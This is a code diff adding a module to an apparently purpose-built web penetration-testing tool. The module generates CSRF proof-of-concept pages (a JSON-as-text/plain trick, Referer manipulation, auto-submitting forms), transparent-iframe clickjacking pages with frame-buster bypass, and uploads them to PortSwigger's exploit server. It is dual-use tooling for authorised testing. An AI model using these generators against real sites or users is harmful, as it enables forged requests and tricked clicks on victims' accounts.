@@ -1,0 +1,262 @@
+"""Proof-of-concept generators: CSRF PoC, clickjacking page, exploit-server upload.
+
+The CSRF generator turns a request from History into an HTML page that makes the
+victim's browser send the same request (cross-site form, or a top-level
+navigation for GET). The clickjacking generator frames a target page under a
+transparent iframe with "click me" decoys. Both pages are plain HTML meant for
+an exploit server (PortSwigger's, or any static host); ``send_to_exploit_server``
+stores one there with a single request.
+"""
+from __future__ import annotations
+
+import html
+import json
+import re
+import time
+from typing import Optional
+from urllib.parse import parse_qsl, urlencode, urlsplit, urlunsplit
+
+import httpx
+
+DEFAULT_HEAD = "HTTP/1.1 200 OK\nContent-Type: text/html; charset=utf-8"
+ENCODINGS = ("auto", "urlencoded", "multipart", "text/plain")
+DELIVERIES = ("form", "navigate")
+REFERRERS = ("", "no-referrer", "unsafe-url")
+
+
+def _attr(s: str) -> str:
+    return html.escape(s, quote=True)
+
+
+def _js(s: str) -> str:
+    """A JS string literal that is also safe inside a <script> element."""
+    return json.dumps(s).replace("<", "\\u003c").replace(">", "\\u003e")
+
+
+def _header(headers: list, name: str) -> str:
+    return next((v for k, v in headers if k.lower() == name), "")
+
+
+def parse_request(method: str, url: str, headers: list, body: Optional[bytes]) -> dict:
+    """What a cross-site page needs: method, action URL, fields and how they are encoded.
+
+    ``fields`` is a list of [name, value]. ``encoding`` is the closest form
+    encoding to the original body; ``json_body`` keeps a JSON body as text,
+    because a form can only fake it with the text/plain trick.
+    """
+    parts = urlsplit(url)
+    ctype = _header(headers, "content-type").lower()
+    body = body or b""
+    out = {"method": method.upper(), "url": url, "fields": [], "encoding": "urlencoded",
+           "json_body": None, "notes": []}
+    if out["method"] == "GET" or not body:
+        out["fields"] = [list(p) for p in parse_qsl(parts.query, keep_blank_values=True)]
+        out["url"] = urlunsplit(parts._replace(query=""))
+        if out["method"] != "GET":
+            out["notes"].append("empty body: the query string is sent as form fields")
+        return out
+    if "multipart/form-data" in ctype:
+        out["fields"], skipped = _multipart_fields(_header(headers, "content-type"), body)
+        out["notes"] += [f"file field '{n}' left out: a form cannot attach a file cross-site" for n in skipped]
+        out["encoding"] = "multipart"
+        return out
+    text = body.decode("utf-8", "replace")
+    if "json" in ctype or text.lstrip()[:1] in ("{", "["):
+        out["json_body"] = text
+        out["encoding"] = "text/plain"
+        out["notes"].append("JSON body: sent as text/plain (works only if the server ignores Content-Type)")
+        return out
+    if "x-www-form-urlencoded" in ctype or ("=" in text and "\n" not in text.strip()):
+        out["fields"] = [list(p) for p in parse_qsl(text, keep_blank_values=True)]
+        return out
+    out["encoding"] = "text/plain"
+    name, sep, value = text.partition("=")
+    out["fields"] = [[name, value]] if sep else [[text, ""]]
+    out["notes"].append("unknown body type: sent as text/plain, byte-exact only up to the form's own '='")
+    return out
+
+
+def _multipart_fields(content_type: str, body: bytes) -> tuple[list[list[str]], list[str]]:
+    """Text fields of a multipart body, in order; names of file fields are returned apart."""
+    m = re.search(r'boundary="?([^";]+)"?', content_type, re.I)
+    if not m:
+        return [], []
+    fields, files = [], []
+    for part in body.split(b"--" + m.group(1).encode("latin-1"))[1:]:
+        if part.startswith(b"--"):
+            break
+        head, sep, value = part.lstrip(b"\r\n").partition(b"\r\n\r\n")
+        if not sep:
+            continue
+        disp = next((l for l in head.decode("latin-1").split("\r\n")
+                     if l.lower().startswith("content-disposition:")), "")
+        name = re.search(r'\bname="([^"]*)"', disp)
+        if not name:
+            continue
+        if re.search(r'\bfilename=', disp):
+            files.append(name.group(1))
+            continue
+        value = value[:-2] if value.endswith(b"\r\n") else value
+        fields.append([name.group(1), value.decode("utf-8", "replace")])
+    return fields, files
+
+
+def _json_trick(body: str) -> list[list[str]]:
+    """Split a JSON object so a text/plain form sends ``name=value`` as valid JSON.
+
+    ``{"a":1}`` becomes name ``{"a":1,"x":"`` and value ``"}`` → ``{"a":1,"x":"="}``.
+    """
+    s = body.strip()
+    if s.endswith("}") and s.startswith("{"):
+        inner = s[:-1].rstrip()
+        sep = "," if inner.rstrip() != "{" else ""
+        return [[inner + sep + '"bw":"', '"}']]
+    name, sep, value = s.partition("=")    # not an object: best effort, the '=' lands where it falls
+    return [[name, value]] if sep else [[s, ""]]
+
+
+def csrf_poc(req: dict, *, fields: Optional[list] = None, method: str = "auto",
+             encoding: str = "auto", delivery: str = "form", auto_submit: bool = True,
+             action: str = "", prestep_url: str = "", referrer: str = "",
+             referrer_query: str = "") -> dict:
+    """Build the CSRF PoC page from ``parse_request`` output and the user's options.
+
+    ``fields`` overrides the parsed fields (the user may drop the token or change
+    a value). ``prestep_url`` is loaded first as an image (e.g. a header
+    injection that sets a cookie); the form is sent when it finishes.
+    ``referrer``: "no-referrer" drops the Referer header, "unsafe-url" sends the
+    full URL; ``referrer_query`` is put in the PoC's own query string with
+    history.pushState so the Referer contains it (e.g. the target's host).
+    """
+    if encoding not in ENCODINGS or delivery not in DELIVERIES or referrer not in REFERRERS:
+        raise ValueError("unknown encoding, delivery or referrer option")
+    m = (req["method"] if method == "auto" else method).upper()
+    if m not in ("GET", "POST"):
+        raise ValueError("a cross-site form can only send GET or POST")
+    enc = req["encoding"] if encoding == "auto" else encoding
+    if fields is None:
+        fields = _json_trick(req["json_body"]) if req.get("json_body") is not None else req["fields"]
+    fields = [[str(n), str(v)] for n, v in fields]
+    target = action.strip() or req["url"]
+    notes = list(req.get("notes", []))
+    head = DEFAULT_HEAD + ("\nReferrer-Policy: unsafe-url" if referrer == "unsafe-url" else "")
+
+    lines = ["<!DOCTYPE html>", "<html>", "<head>"]
+    if referrer == "no-referrer":
+        lines.append('<meta name="referrer" content="no-referrer">')
+    lines += ["</head>", "<body>"]
+    script: list[str] = []
+    if referrer_query:
+        script.append(f"history.pushState('', '', '?' + {_js(referrer_query)});")
+    if delivery == "navigate":
+        if m != "GET":
+            notes.append("top-level navigation is always GET: method set to GET")
+            m = "GET"
+        u = urlsplit(target)
+        q = "&".join(x for x in (u.query, urlencode([tuple(f) for f in fields])) if x)
+        nav = urlunsplit(u._replace(query=q))
+        go = f"document.location = {_js(nav)};"
+        lines.append(f'<a id="bw-go" href="{_attr(nav)}">click</a>')
+    else:
+        enctype = {"multipart": "multipart/form-data", "text/plain": "text/plain"}.get(enc)
+        attrs = f'id="bw-form" action="{_attr(target)}" method="{m}"'
+        if enctype and m == "POST":
+            attrs += f' enctype="{enctype}"'
+        lines.append(f"<form {attrs}>")
+        for n, v in fields:
+            lines.append(f'  <input type="hidden" name="{_attr(n)}" value="{_attr(v)}">')
+        lines.append('  <input type="submit" value="Submit request">')
+        lines.append("</form>")
+        go = "document.getElementById('bw-form').submit();"
+        if m == "GET" and enc != "urlencoded":
+            notes.append("GET forms ignore enctype: fields go in the query string")
+    if prestep_url:
+        lines.append(f'<img src="{_attr(prestep_url)}" style="display:none" '
+                     f'onerror="bwGo()" onload="bwGo()">')
+        script.append("var bwSent = false;")
+        script.append("function bwGo() { if (bwSent) return; bwSent = true; " + go + " }")
+        if not auto_submit:
+            notes.append("a pre-step always sends the request when it finishes")
+    elif auto_submit:
+        script.append(go)
+    if script:
+        lines += ["<script>", *script, "</script>"]
+    lines += ["</body>", "</html>"]
+    return {"html": "\n".join(lines) + "\n", "head": head, "method": m, "encoding": enc,
+            "fields": fields, "notes": notes}
+
+
+def clickjacking_poc(url: str, *, decoys: list, width: int = 1000, height: int = 700,
+                     opacity: float = 0.1, sandbox: bool = False) -> dict:
+    """A transparent iframe over "click" decoys; one decoy per step for multistep.
+
+    ``decoys`` is a list of {"text", "top", "left"} (pixels, inside the frame).
+    ``sandbox`` adds sandbox="allow-forms" so a frame buster script cannot run.
+    Start with opacity 0.1 to line the decoys up, then send it with ~0.0001.
+    """
+    if not url.startswith(("http://", "https://")):
+        raise ValueError("the framed page must be an http(s) URL")
+    if not decoys:
+        raise ValueError("at least one decoy")
+    width, height = max(100, min(int(width), 4000)), max(100, min(int(height), 4000))
+    opacity = max(0.0, min(float(opacity), 1.0))
+    css = [
+        f"  iframe {{ position: relative; width: {width}px; height: {height}px; "
+        f"opacity: {opacity:g}; z-index: 2; border: 0; }}",
+        "  .bw-decoy { position: absolute; z-index: 1; }",
+    ]
+    lines = ["<!DOCTYPE html>", "<html>", "<head>", "<style>", *css, "</style>", "</head>", "<body>"]
+    for d in decoys:
+        top, left = int(d.get("top", 0)), int(d.get("left", 0))
+        lines.append(f'<div class="bw-decoy" style="top: {top}px; left: {left}px;">'
+                     f"{html.escape(str(d.get('text') or 'Click me'))}</div>")
+    sb = ' sandbox="allow-forms"' if sandbox else ""
+    lines.append(f'<iframe src="{_attr(url)}"{sb}></iframe>')
+    lines += ["</body>", "</html>"]
+    return {"html": "\n".join(lines) + "\n", "head": DEFAULT_HEAD}
+
+
+# -- exploit server ----------------------------------------------------------
+ACTIONS = ("STORE", "VIEW_EXPLOIT", "DELIVER_TO_VICTIM", "ACCESS_LOG")
+
+
+def exploit_form(path: str, head: str, body: str, action: str, https: bool) -> bytes:
+    """The form PortSwigger's exploit server expects on POST /."""
+    fields = [("responseFile", path), ("responseHead", head.replace("\r\n", "\n")),
+              ("responseBody", body), ("formAction", action)]
+    if https:
+        fields.insert(0, ("urlIsHttps", "on"))
+    return urlencode(fields).encode()
+
+
+def send_to_exploit_server(server: str, *, html_body: str, head: str = DEFAULT_HEAD,
+                           path: str = "/exploit", action: str = "STORE",
+                           verify_tls: bool = False, timeout: float = 20.0) -> dict:
+    """Store (or deliver) the page on the exploit server; the request lands in History."""
+    from blackwall import config, db, session, target
+
+    if action not in ACTIONS:
+        raise ValueError(f"unknown action: {action}")
+    u = httpx.URL(server.strip())
+    if u.scheme not in ("http", "https") or not u.host:
+        raise ValueError("exploit server must be an http(s) URL")
+    if not path.startswith("/"):
+        path = "/" + path
+    base = str(u.copy_with(path="/", query=None, fragment=None))
+    body = exploit_form(path, head, html_body, action, u.scheme == "https")
+    hdrs = [("Content-Type", "application/x-www-form-urlencoded")]
+    conn = db.connect()
+    try:
+        with httpx.Client(verify=verify_tls, timeout=timeout,
+                          event_hooks={"request": [lambda r: config.enforce_scope(r.url.host)]}) as client:
+            started = time.time()
+            resp, req, _raw, _notes = session.send_sync(
+                client, tool="exploit", method="POST", url=base, headers=hdrs, body=body,
+                follow_redirects=False, verify_tls=verify_tls)
+            flow_id = target._store(conn, "exploit", req, resp, started)
+    finally:
+        conn.close()
+    ok = resp.status_code < 400
+    return {"ok": ok, "status": resp.status_code, "flow_id": flow_id,
+            "exploit_url": base.rstrip("/") + path, "action": action,
+            "location": resp.headers.get("location")}
